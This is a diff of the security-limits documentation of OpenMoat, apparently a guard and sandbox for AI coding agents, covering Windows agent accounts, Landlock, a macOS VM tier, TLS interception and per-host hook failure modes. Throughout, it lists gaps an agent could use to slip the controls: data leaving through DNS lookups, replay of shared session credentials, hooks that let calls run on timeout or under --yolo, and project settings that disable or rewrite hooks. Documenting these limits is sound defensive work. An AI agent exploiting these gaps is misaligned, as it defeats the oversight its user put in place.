+  root there. The boundary record and the score (at most 55/100) say all of this on every
+  run.
+- **`openmoat run` as the Windows agent account (ADR-129, preview).** After an
+  administrator ran `openmoat agent-account setup`, the agent runs as a local account in
+  no group, so it reads only what `Authenticated Users`, `Everyone` and entries naming it
+  grant: your profile (read and run), and not the literal places the policy's read denies
+  name there (deny entries the run sets and reconciles), nor OpenMoat's state, whose list
+  names you and `SYSTEM` only. Its password is encrypted for you with DPAPI, so another
+  account cannot start a process as it. Its hooks relay to the run because their token's
+  user is a SID registered under HKLM, which only an administrator can write. Its network
+  is held by Windows Filtering Platform filters whose user condition names the account: a
+  hard block at the connect, listen and receive-accept layers, and one permit to
+  `127.0.0.1` and `::1` on the eight ports where runs place their proxy, so a program
+  that ignores `HTTP_PROXY` is refused by Windows (T1, T12). It does not hold name lookups
+  (the DNS Client service resolves under its own account, so a lookup can carry data out:
+  the record's `dns` downgrade), programs of another local user listening on the
+  permitted ports, globs and places made during the run, or places outside the profile
+  that the system's lists open to every account. An administrator, or a process with your
+  full access outside the run, can change the account's entries; only an administrator
+  can change its filters (a filter of higher weight in another sublayer cannot override
+  their hard blocks, but an administrator can delete them). `openmoat agent-account
+  status` then reports the drift, and the next run warns and uses the token instead. Such
+  a run scores 95/100, its name lookups the missing `windows_dns` (ADR-135), so
+  `sandbox.strict: true` and `require.run: full-boundary` refuse it; 70/100 without the
+  filters.
 - **What the Standard tier does not cover.** It is as strong as each host's sandbox
   and OpenMoat's translation, and every host version bump must keep the generated keys
   working (`openmoat doctor` names a weakened setting; the differential suite executes
@@ -442,7 +535,12 @@ something OpenMoat claims to stop.
     only each other; a datagram pair, which could be sent to any pathname datagram
     socket the person may write (`/dev/log`), is refused. Where the kernel has
     Landlock ABI 9 (Linux 7.1), Landlock also refuses connecting or sending to a
-    pathname Unix socket made outside the sandbox, beside the filter (ADR-082).
+    pathname Unix socket made outside the sandbox, beside the filter (ADR-082). Where it
+    has ABI 10 (Linux 7.2), Landlock also refuses every UDP bind, connect and send, so no
+    datagram (DNS to any resolver) leaves even if the filter missed a socket (ADR-108).
+    Each run's boundary record carries a protection score of the kernel features in
+    force, and `sandbox.strict: true` refuses a run without all of them (SANDBOX.md
+    "The protection score and strict mode").
   - The agent shares the user's terminal. Typing into it is refused: `TIOCSTI` on
     macOS (Seatbelt), `TIOCSTI` and `TIOCLINUX` on Linux (the seccomp filter, also
     inside `--isolate`), whatever the kernel's `dev.tty.legacy_tiocsti` says.
@@ -457,7 +555,8 @@ something OpenMoat claims to stop.
   `openmoat run` prints each allowance before the agent starts. What it stops in an allowed
   project script, per operating system, and the gaps above, are executed in CI and
   listed in [EVIDENCE.md](EVIDENCE.md).
-- **The Isolated tier (`openmoat run --isolate`) is Linux only so far.** bubblewrap gives
+- **The Isolated tier (`openmoat run --isolate`) is bubblewrap on Linux and a Linux guest
+  on macOS (a preview).** On Linux bubblewrap gives
   the agent a root with only the project, the read roots, the `--write` paths and an
   empty temp directory, and a network namespace whose only exit is OpenMoat's proxy,
   with the Lightweight tier's Landlock rules and seccomp filter inside
@@ -471,8 +570,19 @@ something OpenMoat claims to stop.
   commands; ADR-090 designs a copy workspace for unattended runs that would close it. The agent and its scripts
   still share one sandbox, so everything the agent needs (its state, its API host,
   the credentials in its environment) its scripts get too. It depends on bubblewrap and
-  on the kernel's user namespaces, which have their own CVE history. On macOS it
-  refuses until it has a virtual machine (#175).
+  on the kernel's user namespaces, which have their own CVE history. On macOS
+  (`--isolate` or `--vm`, ADR-146) the agent runs in a guest of Apple's Virtualization
+  framework on a kernel of its own, with the same covers inside the shared project, no
+  network device (vsock to the proxy and the guard relay only) and an image whose
+  digests are checked before the boot. What it relies on and leaves: an escape from the
+  guest through the hypervisor or the framework is Apple's to fix and would also reach
+  every other VM product on macOS; the guest kernel and root image are the person's,
+  and OpenMoat trusts what they pinned; files are read once for the digest and handed
+  to the framework by path, so a change between the two on the person's own disk is
+  not caught; a denied name created during the run where no placeholder stood stays
+  open, as on Linux; side channels between guest and host (caches, timing) remain. One
+  boot has been observed, on an Intel Mac with the reference image and a test command;
+  a real agent in the guest has not been tried (ADR-146 "Evidence").
 - **Project scripts run arbitrary code.** `npm test`, `npm run *`, `cargo test`,
   `cargo run`, `make`, `make test`, `pytest`, `python -m venv` and similar are allowed
   by `dev-shell`. They run whatever the project's scripts, build files and test files
@@ -626,7 +736,8 @@ something OpenMoat claims to stop.
   needs review itself); a program the command names through a variable whose value the
   line does not show; code that a program loads on its own (`import helper` of a
   written `helper.py`, `require('./lib')`, a `conftest.py`, a git hook); commands in a
-  shell OpenMoat does not parse (PowerShell, `cmd`), which defer to the agent; and
+  shell OpenMoat does not parse (`cmd`, a PowerShell line it does not read in full),
+  which defer to the agent; and
   inline code whose built text the scan does not recognise as built (an API or a
   builder not on its lists). The hosts' sandbox state is read from their settings as
   `openmoat status` reads it, so a flag that turns a sandbox off when the agent starts
@@ -653,9 +764,21 @@ something OpenMoat claims to stop.
   the audit log the issue must be recorded in first. What it does not stop: Claude Code keeps the credential in the session's environment file
   (`CLAUDE_ENV_FILE`, under `~/.claude/session-env/`) and runs that file's lines before
   each Bash command, by its own account inlining them into the command line it starts.
-  OpenMoat makes the file owner-only, but a process of the same user that can read
+  OpenMoat makes the file readable by the person's account alone, but a process of the same user that can read
   another session's file, or the command lines of its shell, can send as that session.
-  A tainted session that does so sends under a clean session's taint. The default
+  A tainted session that does so sends under a clean session's taint, until that
+  session ends. Every process the session's commands start, a background one
+  included, inherits the credential: under the hook alone Claude Code, not OpenMoat,
+  starts them, and each needs it to reach the network, so it cannot be narrowed below
+  the session. What limits such a process is what limits the session: the policy's
+  allow rules and the session's taint at the proxy, a secret's `allow` rules inside a
+  decrypted tunnel, the 24-hour expiry, and the session's end. Claude Code's
+  `SessionEnd` hook records the end; from then on the proxy refuses every credential
+  issued to the session before it (`407`, the helper protocol too) and closes its open
+  connections at their next taint check, so neither a process the session left running
+  nor anyone it handed the credential to can replay it; a resume issues a new one
+  (ADR-150). A session Claude Code does not end through the hook (killed, crashed, the
+  hook timed out, hooks turned off) keeps its credential until it expires. The default
   policy does not deny reading `~/.claude/session-env/` to sandboxed commands, since
   whether Claude Code reads the file from inside the sandbox is not documented; a
   policy that denies it closes that path where Claude Code reads the file outside.
@@ -756,18 +879,28 @@ something OpenMoat claims to stop.
   - the owner host itself misusing the token. Its plain-HTTP answer to a request the
     value went into is searched for the value, as a terminated tunnel's answer is: the
     connection closes before the value reaches the agent, and a `proxy-secret` row says
-    so. That search reads the raw stream: a value the host sends compressed, encoded or
-    split by a chunked body's framing is not recognised there (the terminated path reads
-    the framing and forces `identity`), and later requests on the same connection carry
-    no value, so their answers are not searched;
+    so. The request asks for `Accept-Encoding: identity` in place of the agent's
+    codings, as in a terminated tunnel. That search reads the raw stream: a value the
+    host sends compressed anyway, encoded or split by a chunked body's framing is not
+    recognised there (the terminated path reads the framing and refuses an answer with
+    a content coding), and later requests on the same connection carry no value, so
+    their answers are not searched;
   - traffic that does not go through `openmoat proxy`: the agent's own requests and
     in-process tools; every host sandbox command unless the policy sets
     `sandbox.proxy_port`; and even then, under Codex, every command whose Codex was
     started without `HTTP(S)_PROXY` naming it (ARCHITECTURE.md §13).
-- **TLS termination (ADR-043) puts the value into HTTPS, inside `openmoat run` only.**
+- **TLS termination (ADR-043) puts the value into HTTPS, inside `openmoat run`, and
+  for Claude Code sessions under `sandbox.proxy_tls_sessions` (ADR-141 §4).**
   For a secret that says `tls: terminate`, the run's proxy decrypts the agent's tunnel to
   the host with a leaf its own CA signs, checks each request and adds the value outside
-  the sandbox. What it defends against:
+  the sandbox. With `sandbox.proxy_tls_sessions: true` in the person's own policy, the
+  standalone `openmoat proxy` does the same for a Claude Code session whose
+  `SessionStart` hook gave it the CA's certificate (a credential with the trust mark,
+  signed, so a session cannot add it); every other session's tunnel is relayed with the
+  placeholder. A repository policy or pack that sets it does not load. What it widens: the
+  session's TLS clients trust OpenMoat's CA for the hosts its name constraints permit;
+  the key stays in `~/.moat/proxy-ca/`, which `kernel-self` denies. What it defends
+  against:
   - *The agent reading the value back.* The answer is searched for every brokered value
     and stopped before one, raw and without its chunked framing; `Accept-Encoding` is
     forced to `identity` and an answer with any other content coding is refused.
@@ -783,7 +916,7 @@ something OpenMoat claims to stop.
   - *A forged upstream.* The proxy verifies the host's certificate against the system's
     roots with the CONNECT host as the name, before any byte of the request is sent.
   - *The CA's key.* `openmoat proxy ca init` is person-only (`kernel-self` denies an
-    agent's run of it, also under the pseudo-terminal wrappers); the key is owner-only in
+    agent's run of it, also under the pseudo-terminal wrappers); the key is readable by the person's account alone in
     `~/.moat/proxy-ca/`, which `kernel-self` denies reading and no sandbox OpenMoat writes
     grants (Seatbelt, Landlock and bubblewrap in `openmoat run`; Claude Code's
     `denyRead`; Codex and Cursor grant named paths only). `openmoat run` refuses to start
@@ -807,6 +940,47 @@ something OpenMoat claims to stop.
     in the run can only change what it itself trusts;
   - while the run lasts, plaintext of terminated requests and answers in the proxy's
     memory (outside the sandbox).
+- **The standalone proxy's TLS interception is attack surface (ADR-043, ADR-062,
+  ADR-141 §4, ADR-150).** With a proxy CA, `openmoat proxy` decrypts the tunnels of
+  Claude Code sessions to `requests:` hosts, and with `sandbox.proxy_tls_sessions` to
+  the hosts of `tls: terminate` secrets. Three parts can be attacked, each with its
+  limit:
+  - *The CA's key.* Whoever holds it can sign a certificate that every session given
+    the trust files accepts for the CA's hosts. It is made by `openmoat proxy ca init`
+    alone (person-only), written owner-only (0600) in `~/.moat/proxy-ca/`, refused when
+    others may read it or replace its folder, and pinned in the policy lock. No sandbox
+    OpenMoat writes lets a command read it: tests check Seatbelt's profile, Claude Code's
+    `denyRead`, Landlock's grants and the Isolated tier's mounts (the `proxy_keys` tests
+    in `crates/openmoat-cli/src/sandbox/`), and `kernel-self` denies it to the agent's
+    own tools. A session gets the certificate, never the key. The CA's name constraints
+    limit it to the hosts it was made for, with no IP address, so a stolen key signs
+    for nothing else. Leaf certificates are made in memory per host, never written, and
+    valid for three days at most. Rotation is `openmoat proxy ca init` again, then a
+    restart of the proxy ([USAGE.md](USAGE.md)); a session started before it trusts the
+    old certificate, whose key is gone, until it starts again. Limits: a process of the
+    person's own account outside every sandbox can read the key, as it can every file
+    of that account; and the CA lasts a year unless rotated.
+  - *TLS and HTTP parsing.* The agent's side of a decrypted tunnel and the host's
+    answer are parsed by the proxy, outside the sandbox. TLS is rustls (HTTP/1.1 only,
+    HTTP/2 refused in the handshake); HTTP is `httparse` and the proxy's own body and
+    answer readers. The `proxy_parse` fuzz target covers the request head and the
+    `ClientHello` before a tunnel; `tunnel_exchange` covers the exchange inside one: the
+    head and its `Host` against the CONNECT host, the leak check, the request and
+    `allow` rules, chunked and sized bodies, one request per tunnel, and the answer's
+    search for brokered values, and asserts that no second request, no other host's
+    secret and no brokered value in an answer gets through. Limits: rustls's own
+    parsing is not fuzzed here (rustls fuzzes it upstream), and a parser bug the fuzzers
+    have not found runs with the proxy's rights: the secrets' values and the CA's key
+    are in its memory.
+  - *Credential inheritance.* Which session a tunnel belongs to, and whether it may be
+    decrypted, comes from the session's proxy credential, which every process of the
+    session inherits (the item "A proxy credential is shared by everything in its
+    session" above). The trust mark is signed, so a session issued without the trust
+    files is never decrypted and cannot claim to be one
+    (`crates/openmoat-cli/src/proxy_session/tests.rs`,
+    `crates/openmoat-proxy/src/session/tests.rs`). Limits: a process that holds a
+    session's credential sends as that session, under its taint and rules, until the
+    credential expires or the session ends.
 - **By default the host sandboxes' own proxies decide network.** The default is no
   `sandbox.proxy_port`. Claude Code's and Codex's proxies then enforce the policy's
   domain names, with no direct route out. They do not write OpenMoat's audit log and
@@ -894,8 +1068,27 @@ something OpenMoat claims to stop.
   | Exit 2 | blocks | blocks when stderr is not empty | blocks | blocks (the plugin; with or without a readable deny) | blocks when it prints something (stdout, else stderr, is the reason); silent, runs the call | blocks (the reason from a `block` on stdout, else stderr) | not read: only a `cancel` on stdout blocks, which the script passes on from `guard` | blocks (the reason from stderr; a `block` on stdout blocks whatever the exit code) | not documented (*unverified*); the plugin guide says a non-zero exit is ignored, so OpenMoat blocks with `deny` on stdout and exit 0 (ADR-100) | blocks | blocks (stderr is the reason; stdout is not read) | blocks (stderr, else a JSON `reason`, is the reason); 49 also halts the turn |
   | Ours: malformed or truncated payload, unknown event | deny, exit 2 | deny, exit 2 | deny, exit 2 | deny, exit 2 | deny, exit 2 | deny, exit 2 | deny (`cancel`) | deny, exit 2 | deny on stdout, exit 0 | deny, exit 2 | deny, exit 2 | deny, exit 2 |
   | Ours: tool OpenMoat does not know | defer (no output: Claude Code's own prompt and rules decide), rule `ungoverned`, recorded | as Claude Code | a tool naming a path is checked as writing it (reading it only for Cursor's listing and search tools); otherwise `tool.unknown` with whatever else its arguments name (paths and URLs by their look, commands), which needs review (sent as a deny) | every tool reaches the plugin; one OpenMoat does not know is `tool.unknown` together with the paths, URLs and commands its arguments name (POLICY.md §6), which defers when they name nothing denied | every tool reaches the hook (matcher `*`); one OpenMoat does not know is `tool.unknown` with what its arguments name, as OpenClaw's; its to-do, tracker, plan, skill and subagent tools are `ungoverned` | every tool reaches the hook (no matcher); one OpenMoat does not know is `tool.unknown` with what its arguments name, as OpenClaw's; its to-do, clarify, session-search, skill-list and subagent tools are `ungoverned` | every tool reaches the hook; one OpenMoat does not know is `tool.unknown` with what its arguments name, as OpenClaw's, and a `<server>__<tool>` one the MCP tool `mcp__<server>__<tool>`; `ask_question` and `submit_and_exit` are `ungoverned` | every tool reaches the hook (no matcher); one OpenMoat does not know is `tool.unknown` with what its arguments name, as OpenClaw's; Code Mode's `list_functions` and `get_function_details` are `ungoverned` | checked for the paths, URLs and commands its arguments name; `tool.unknown` decides the tool itself (a `defer` is answered as `allow`, which leaves it to the host's own policy) | as Claude Code | every tool reaches the hook (matcher `*`); one OpenMoat does not know is `tool.unknown` with what its arguments name, as OpenClaw's; its to-do, question, plan-mode and tool-search tools are `ungoverned` | every tool reaches the hook (no matcher); one OpenMoat does not know is `tool.unknown` with what its arguments name, as OpenClaw's, an `mcp_<server>_<tool>` one the MCP tool of that name; a subagent start needs review (sent as a deny); its to-do, question, job and log tools are `ungoverned` |
-  | Ours: no decision within 30 s (`GUARD_BUDGET_S`) | deny, exit 2; listed in `~/.moat/guard-hangs.log`, not the audit log | same | same | same | same | same | same | same | deny on stdout, exit 0 | same | same | same |
+  | Ours: no decision by the guard's deadline (30 s, `GUARD_BUDGET_S`, or the host's shortest limit less 5 s: 25 s for Hermes Agent; ADR-120) | deny in the payload's event's format, exit 2, written once by a watchdog thread whatever the decision is stuck on; listed in `~/.moat/guard-hangs.log`, and in the audit log as `hook-deadline` where it can still be written | same | same | same | same | same, at 25 s | same | same | deny on stdout, exit 0 | same | same | same |
+  | Ours: the guard cannot answer at all before the host's limit (stopped, or killed with the hook command) | the host's "Hook times out" row | same | same | same | same | same | same | same | same | same | same | same |
   | Ours: hook missing, out of date or naming a binary that does not exist | `openmoat status` and `openmoat doctor`: `not protected` | same | same, and an entry without `failClosed: true` | same (the plugin file and its `openclaw.json` entries); a plugin that has not reported loading since it was written or OpenClaw changed is a note (ADR-042) | same | same, and a hook its `shell-hooks-allowlist.json` does not approve or an entry without `fail_closed: true` | same (the script, which OpenMoat owns whole) | same, and an entry without `on_failure: block` (stale) | same, and an entry with `enabled` not `true` | not applicable: `cn` fires no hooks (below) | same, and `disableAllHooks` in its settings | same |
+
+  With OpenMoat's hook entry as `openmoat init` writes it (the fail-closed flags above,
+  and the hook command's own exit 2 where the guard could not run, ADR-109), each agent
+  has one state, derived from its `HostSpec::hook_failure` (`HookFailure::state`):
+  **fails closed**; **fails open**: the Cline CLI (its hook script cannot start on native
+  Windows, and Cline has no setting that blocks a failed hook) and the Continue CLI (it
+  runs no hooks); or **fails closed from a version**: Claude Code from 2.1.295, with
+  `onFailure: "block"` on OpenMoat's entry, and open before. The generated table in
+  [LIMITS.md](LIMITS.md#if-the-hook-fails) lists every agent's state. A hook that fails
+  open is a gap only when the hook fails, but nothing then checks the call. Two ways close
+  it: an agent version that blocks (update it, then run `openmoat init`, which writes the
+  flag), or `openmoat run`, whose OS sandbox holds whether or not the hook answers. With
+  `sandbox.strict: true` in the person's policy, `openmoat guard` denies every call of an
+  agent whose hook fails open with `hook-fails-open`, outside `openmoat run`: for Claude
+  Code, unless every copy found on `PATH` and in an editor extension reports 2.1.295 or
+  later and OpenMoat's entry carries the flag; a version that cannot be read is a refusal
+  (ADR-149). `openmoat doctor` names each such agent with its fix, and `doctor --verbose`
+  lists every agent's state.
 
   What `openmoat status` and `openmoat doctor` print as each host's `known gaps`, and what the
   host does when its hook fails, generated from its `HostSpec` (`gaps`,
@@ -904,19 +1097,19 @@ something OpenMoat claims to stop.
 
   <!-- generated:hosts-gaps -->
   - **Claude Code.** Known gaps: file tools, WebFetch and MCP servers run outside the OS sandbox; before Claude Code 2.1.295 calls run unchecked if the hook binary is missing or crashes. When the hook fails: before 2.1.295 runs the call when the hook is missing, cannot start, exits non-zero other than 2, or times out (default 600 s); from 2.1.295 blocks it (`openmoat init` sets `onFailure: "block"`); on Windows without Git for Windows or Git Bash, before 2.1.310 a hook's block, its exit 2 included, can still let the call through.
-  - **Codex.** Known gaps: web search, hosted tools, code mode's `exec`/`wait` and `request_permissions` are not hooked; what `write_stdin` types into a running command is not hooked, so a command that starts a shell, REPL, editor or login without its own commands needs review; reviews become denies; Codex skips a new or changed hook until the person trusts it in `/hooks`, and `[features] hooks = false` turns hooks off (`openmoat status` and `doctor` report that); calls run unchecked if the hook binary is missing or crashes. When the hook fails: runs the call when the hook is missing, cannot start, exits non-zero other than 2 (or 2 with nothing on stderr), or times out (default 600 s).
+  - **Codex.** Known gaps: web search, hosted tools, code mode's `exec`/`wait` and `request_permissions` are not hooked; what `write_stdin` types into a running command is not hooked, so a command that starts a shell, REPL, editor or login without its own commands needs review; reviews become denies; Codex skips a new or changed hook until the person trusts it in `/hooks`, and `[features] hooks = false` turns hooks off (`openmoat status` and `doctor` report that); a call runs unchecked if the guard cannot answer at all before the hook's time limit (stopped, or killed with the hook command). When the hook fails: blocks the call when `openmoat` is missing, cannot start or is killed (the hook command exits 2 with a reason itself then); a slow hook is denied by the guard itself after 30 s, before the 600 s limit `openmoat init` writes (ADR-120); runs the call only when the guard cannot answer at all before that limit (stopped, or killed with the hook command).
   - **Cursor.** Known gaps: commands Cursor runs outside its sandbox (a rerun or call its Auto-review classifier approves, Run Everything mode, the CLI without `--sandbox enabled`) are not confined; file-tool reviews become denies; Task and tools that name no path are not hooked; a failed hook blocks the call. When the hook fails: runs the call when the hook is missing, crashes or times out, unless the hook entry sets `failClosed: true`; then it blocks the call.
   - **OpenClaw.** Known gaps: no OS sandbox from OpenMoat; parameters another plugin changes are undone, except where that plugin also asks for approval (OpenClaw then keeps the parameters the person approved) or runs after OpenMoat's last handler, at the same lowest priority or a lower one (`-Infinity`); OpenClaw's process input is not checked; calls run unchecked if the Gateway does not load the plugin (`openmoat status` and `doctor` say when it has not reported loading since it or OpenClaw changed); a failed or slow hook blocks the call. When the hook fails: blocks the call when OpenMoat's plugin throws or times out (OpenClaw's `before_tool_call` fails closed), and the plugin blocks when `openmoat` is missing, crashes or does not answer; runs the call unchecked when the Gateway does not load the plugin (a load error leaves the plugin `status: "error"` and the Gateway running).
-  - **GitHub Copilot CLI.** Known gaps: a hook that times out lets the call run; `disableAllHooks` in Copilot's user or a repository's `settings.json` turns the hook off (`openmoat status` and `doctor` report it); MCP tools are told apart from built-in ones only by name, so a changed server is traced by its `<server>-` prefix; reviews become denies in autopilot; no OS sandbox is configured. When the hook fails: blocks the call when the hook cannot start, crashes or exits non-zero; runs it when the hook times out (`timeoutSec`, 600 s as `openmoat init` writes it) or its file is gone.
+  - **GitHub Copilot CLI.** Known gaps: a hook that cannot answer at all before its time limit (its process stopped) lets the call run; `disableAllHooks` in Copilot's user or a repository's `settings.json` turns the hook off (`openmoat status` and `doctor` report it); MCP tools are told apart from built-in ones only by name, so a changed server is traced by its `<server>-` prefix; reviews become denies in autopilot; no OS sandbox is configured. When the hook fails: blocks the call when the hook cannot start, crashes or exits non-zero; a slow hook is denied by the guard itself after 30 s, before the `timeoutSec` of 600 s `openmoat init` writes (ADR-120); runs the call when the guard cannot answer at all before that limit (stopped, or killed with the hook command) or the hook's file is gone.
   - **pi.** Known gaps: no OS sandbox from OpenMoat; pi has no approval step of its own, so a call OpenMoat defers runs; an input change by an extension pi loads after OpenMoat's (a package's) and an extension that replaces a built-in tool are not checked; a trusted project's `.pi` settings and extensions load with the agent's rights; calls run unchecked if pi does not load the extension (`openmoat status` and `doctor` report a settings entry that turns it off, and a session pi wrote since the extension or pi changed without the extension reporting that it loaded); a failed or slow hook blocks the call. When the hook fails: blocks the call when OpenMoat's extension throws (pi's `tool_call` fails closed), and the extension blocks when `openmoat` is missing, crashes or does not answer within 45 s; runs the call unchecked when pi does not load the extension (`--no-extensions`, or an `extensions` entry in pi's or a trusted project's settings that turns it off).
-  - **Gemini CLI.** Known gaps: no OS sandbox from OpenMoat; in a folder Gemini CLI does not trust it runs no settings hooks at all and asks the person before every tool instead; a project's `.gemini/settings.json` can turn hooks off or add a hook that rewrites a call's arguments (`openmoat status` and `doctor` warn about one); extension hooks run beside OpenMoat's; a search without a `dir_path` is checked over the working directory and the `context.includeDirectories` of the user and project settings, not over directories added with `--include-directories` or `/directory add`; a hook that times out lets the call run. When the hook fails: runs the call when the hook times out, is killed by a signal or exits 1 (Gemini CLI has no fail-closed setting); blocks it when the hook exits 2, or exits with any other code and prints something, as a missing `openmoat` does.
+  - **Gemini CLI.** Known gaps: no OS sandbox from OpenMoat; in a folder Gemini CLI does not trust it runs no settings hooks at all and asks the person before every tool instead; a project's `.gemini/settings.json` can turn hooks off or add a hook that rewrites a call's arguments (`openmoat status` and `doctor` warn about one); extension hooks run beside OpenMoat's; a search without a `dir_path` is checked over the working directory and the `context.includeDirectories` of the user and project settings, not over directories added with `--include-directories` or `/directory add`; a hook that cannot answer at all before its time limit (its process stopped) lets the call run. When the hook fails: blocks the call when `openmoat` is missing or killed, which the hook command turns into exit 2 with a reason (ADR-109); a slow hook is denied by the guard itself after 30 s, before the 600 s limit `openmoat init` writes (ADR-120); runs the call only when the guard cannot answer at all before that limit (stopped, or killed with the hook command): Gemini CLI has no fail-closed setting.
   - **OpenCode.** Known gaps: no OS sandbox from OpenMoat; OpenCode 1 plugins cannot prompt, so a review is a deny that says how to approve it; OpenCode before 1.3.4 is not supported; other plugins and custom tools run in OpenCode's process with the agent's rights, and a project's load at start with no prompt; a project's `-openmoat` turns OpenMoat off in OpenCode 2; OpenCode 2's `--auto` approves OpenMoat's reviews; the person's `!` shell commands are not checked; calls run unchecked if OpenCode does not load the plugin (`--pure`, `OPENCODE_PURE`, a load error; `openmoat status` and `doctor` say when it has not reported loading since it or OpenCode changed); a failed or slow hook blocks the call. When the hook fails: blocks the call when OpenMoat's plugin throws (OpenCode's `tool.execute.before` and `execute.before` fail closed), and the plugin blocks when `openmoat` is missing, crashes or does not answer within 45 s; runs the call unchecked when OpenCode does not load the plugin (OpenCode 1's `--pure` or `OPENCODE_PURE`, OpenCode 2's `-openmoat` in `plugins`, or an error loading it).
   - **Hermes Agent.** Known gaps: no OS sandbox from OpenMoat; what an `execute_code` script does itself is not checked (its tool calls are); a plugin, another hook's `modify` or tool middleware can rewrite a call's arguments after the check; terminal commands on a remote backend (docker, ssh, modal, …) are checked as local ones; the in-session `/yolo` toggle and `hermes -z` approve a review unseen without OpenMoat seeing it; relative paths are checked against the Hermes process's directory, not the session's; another profile, or `HERMES_SAFE_MODE=1`, runs without the hook; an internal error in Hermes's hook dispatcher runs the call unchecked; a changed `config.yaml` is caught on the next call. When the hook fails: blocks the call when the hook cannot start, times out, exits non-zero without a decision or prints something that is not JSON (`fail_closed: true`, which `openmoat init` sets), and when it has not answered within `plugins.hook_callback_timeout` (30 s by default); runs every call unchecked when the hook is not registered: missing from `config.yaml` or from `shell-hooks-allowlist.json` in a gateway, cron or ACP session, another profile, or `HERMES_SAFE_MODE=1`; runs a call unchecked when Hermes's own hook dispatcher raises an error, which it catches and proceeds past.
-  - **Cline CLI.** Known gaps: the Cline VS Code extension is not covered (it reads hooks only from `~/Documents/Cline/Hooks` and a workspace's `.clinerules/hooks`); no OS sandbox from OpenMoat; `--yolo` runs no hooks, and `--config`, `--hooks-dir` or a moved `CLINE_DIR` that OpenMoat did not install into skip the hook; reviews become denies, and a deny ends Cline's run; Cline approves calls on its own by default (`--auto-approve`), so a call OpenMoat defers usually runs; another `PreToolUse` file or plugin can rewrite a call's input (`overrideInput`) after OpenMoat checked it (`openmoat status` and `doctor` name the ones they find), and a workspace's `.cline/hooks` and `.clinerules/hooks` run with the agent's rights (writing them needs review, `runs-later`; under `openmoat run` commands cannot write them); the provider's own `web_search` runs without a hook; on native Windows the script does not run. When the hook fails: blocks the call when `openmoat` is missing, crashes or answers nothing (OpenMoat's hook script prints Cline's `cancel` itself); runs the call when the script cannot start (no `sh`, as on native Windows), when Cline kills it after 120 s, and when Cline runs no hooks (`--yolo`); Cline has no setting that blocks a failed hook.
+  - **Cline CLI.** Known gaps: the Cline VS Code extension is not covered (it reads hooks only from `~/Documents/Cline/Hooks` and a workspace's `.clinerules/hooks`); no OS sandbox from OpenMoat; `--yolo` runs no hooks, and `--config`, `--hooks-dir` or a moved `CLINE_DIR` that OpenMoat did not install into skip the hook; reviews become denies, and a deny ends Cline's run; Cline approves calls on its own by default (`--auto-approve`), so a call OpenMoat defers usually runs; another `PreToolUse` file or plugin can rewrite a call's input (`overrideInput`) after OpenMoat checked it (`openmoat status` and `doctor` name the ones they find), and a workspace's `.cline/hooks` and `.clinerules/hooks` run with the agent's rights (writing them needs review, `runs-later`; under `openmoat run` commands cannot write them); the provider's own `web_search` runs without a hook; on native Windows the script does not run. When the hook fails: blocks the call when `openmoat` is missing, crashes or answers nothing (OpenMoat's hook script prints Cline's `cancel` itself); a slow hook is denied by the guard itself after 30 s, before Cline's fixed 120 s limit (ADR-120); runs the call when the script cannot start (no `sh`, as on native Windows), when the guard cannot answer at all before Cline kills the script after 120 s (stopped, or killed with the script), and when Cline runs no hooks (`--yolo`); Cline has no setting that blocks a failed hook.
   - **goose.** Known gaps: no OS sandbox from OpenMoat; Code Mode's `execute_javascript` calls other tools without the hook, so it needs review (a deny in goose); goose loads plugins once, from the directory it starts in: a project's `.agents/plugins/` can add hooks or a plugin named `openmoat` that replaces OpenMoat's, and its `.config/goose/settings.json` can turn OpenMoat's off (`openmoat status` and `doctor` report goose not protected in a directory whose plugin replaces OpenMoat's, and warn about the settings and the other plugins' hooks); `plugins` in `config.yaml` can turn it off; the shell on Windows is `cmd` (or `GOOSE_SHELL`), which OpenMoat leaves to goose; with `GOOSE_PATH_ROOT` the moved plugin directory is pinned but not in the default policy; a changed `hooks.json` is caught on the next call. When the hook fails: blocks the call when the hook cannot start (goose runs it with `sh`, on Windows too), times out, gets no payload, exits non-zero without a block or prints anything but a decision (`on_failure: block`, which `openmoat init` sets); runs every call unchecked when goose does not load OpenMoat's plugin: listed in `disabledPlugins` of a `settings.json`, set `enabled: false` under `plugins` in `config.yaml`, replaced by a project plugin named `openmoat`, or a `hooks.json` goose cannot read.
-  - **Antigravity CLI.** Known gaps: hook only: no OS sandbox from OpenMoat (`enableTerminalSandbox` is the person's to set, or `openmoat run`); what the hook sees is taken from the documentation: whether MCP and subagent calls fire hooks, and the name a hook receives for an MCP tool, are not documented, so `invoke_subagent`, `define_subagent` and `schedule` need review; a hook file or plugin of a project can add hooks that rewrite a call's arguments (`overwrite`) after OpenMoat checked it, and how a project's `.agents/hooks.json` merges with the person's is not documented (`openmoat status` and `doctor` warn about one, and report a project entry that sets OpenMoat's off); whether hooks run in a workspace the CLI does not trust and where `/hooks` keeps its on/off state are not documented; `--dangerously-skip-permissions` auto-approves permission requests, which OpenMoat cannot see (a saved `toolPermission: always-proceed` it reads, and a review there is a deny), and whether `force_ask` reaches a person there or under `-p` is not documented; a call in a multi-root session is decided against the first workspace; `PostToolUse` carries no output, so no injected-input checks; plugins under `~/.gemini/config/plugins` are written only by a person (`kernel-self`) but are not reported; the shell that runs hooks and `run_command` on Windows is not documented. When the hook fails: blocks the call when the hook cannot start or exits non-zero without output, as the weekly real-agent run of 2026-11-12 observed on Linux and macOS (the documentation does not say); what a timed-out hook or output that is not its JSON does is not documented, so OpenMoat assumes the call runs then (the guard itself answers a deny on stdout, with exit 0, on every error it can catch).
-  - **Qwen Code.** Known gaps: preview: built from Qwen Code's documentation and source, not yet run against a real `qwen`; no OS sandbox from OpenMoat (Qwen Code's own `--sandbox` is the person's to turn on); a hook that fails or times out lets the call run; a project's `.qwen/settings.json` may turn hooks off (`disableAllHooks`) or add a hook that rewrites a call's arguments (`updatedInput`), once the person approves it or trusts the folder (`openmoat status` and `doctor` warn about one); extension hooks run beside OpenMoat's; `--safe-mode` and `--bare` run no hooks; a change Qwen Code makes to `settings.json` itself (a model or theme) is drift until `openmoat init` or `openmoat doctor --accept`; on Windows the entry runs through PowerShell, which was not tried. When the hook fails: runs the call when the hook is missing, cannot start, crashes, exits non-zero other than 2 without a decision, prints JSON it cannot read, or times out (600 s as `openmoat init` writes it); Qwen Code has no setting that blocks a failed hook.
